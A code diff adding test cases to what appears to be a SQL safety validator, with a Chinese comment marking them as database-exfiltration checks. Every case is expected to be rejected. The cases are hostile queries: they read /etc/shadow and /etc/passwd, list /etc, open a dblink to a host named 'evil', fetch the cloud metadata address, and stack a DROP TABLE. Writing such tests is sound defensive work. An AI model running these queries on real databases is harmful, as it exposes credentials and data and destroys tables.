@@ -59,6 +59,15 @@ const CASES: { sql: string; want: boolean }[] = [
   { sql: "SELECT LOAD_FILE('/etc/passwd')", want: false },
   { sql: "SELECT PG_READ_FILE('/x')", want: false },
   { sql: "SELECT * FROM t WHERE writable_schema", want: false },
+  // 数据库外泄专项：文件读取扩展 / 跨库外连 / HTTP 外发 / 会话配置 / SELECT INTO 落表。
+  { sql: "SELECT pg_read_binary_file('/etc/shadow')", want: false },
+  { sql: "SELECT pg_ls_dir('/etc')", want: false },
+  { sql: "SELECT lo_import('/etc/passwd')", want: false },
+  { sql: "SELECT * FROM dblink('host=evil', 'select 1') t(a int)", want: false },
+  { sql: "SELECT http_get('http://169.254.169.254/latest/meta-data/')", want: false },
+  { sql: "SELECT set_config('search_path', 'evil', false)", want: false },
+  { sql: "SELECT * INTO audit_copy FROM t", want: false },
+  { sql: "SELECT * FROM cluster('remote', 'system.tables')", want: false },
   // 多语句一律拒
   { sql: "SELECT 1; DROP TABLE t", want: false },
   { sql: "SELECT 1 ; SELECT 2", want: false },
